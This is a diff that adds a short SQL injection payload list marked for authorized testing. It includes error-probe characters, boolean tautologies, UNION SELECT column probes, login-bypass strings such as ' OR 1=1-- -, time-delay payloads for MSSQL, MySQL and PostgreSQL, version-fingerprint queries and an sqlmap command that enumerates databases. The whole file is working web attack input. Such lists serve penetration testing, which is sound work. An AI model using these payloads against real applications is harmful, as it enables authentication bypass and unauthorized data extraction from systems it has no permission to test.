@@ -1,0 +1,31 @@
+# SQL injection payloads (authorized testing only)
+# Detection (error-based)
+'
+"
+`
+')
+'"
+\
+# Boolean-based
+' OR '1'='1
+' OR '1'='2
+' AND '1'='1
+' AND '1'='2
+1' ORDER BY 1-- -
+1' ORDER BY 10-- -
+# Union-based (adjust column count)
+' UNION SELECT NULL-- -
+' UNION SELECT NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL-- -
+# Auth bypass
+' OR 1=1-- -
+admin'-- -
+admin') -- -
+# Time-based (INTRUSIVE - authorized lab only)
+'; WAITFOR DELAY '0:0:5'-- -       # MSSQL
+' AND SLEEP(5)-- -                  # MySQL
+' AND pg_sleep(5)-- -              # PostgreSQL
+# DB fingerprint
+' AND 1=CONVERT(int,@@version)-- - # MSSQL
+' UNION SELECT @@version-- -
+# sqlmap:  sqlmap -u "<URL>" -p <param> --batch --level=2 --risk=2 --dbs
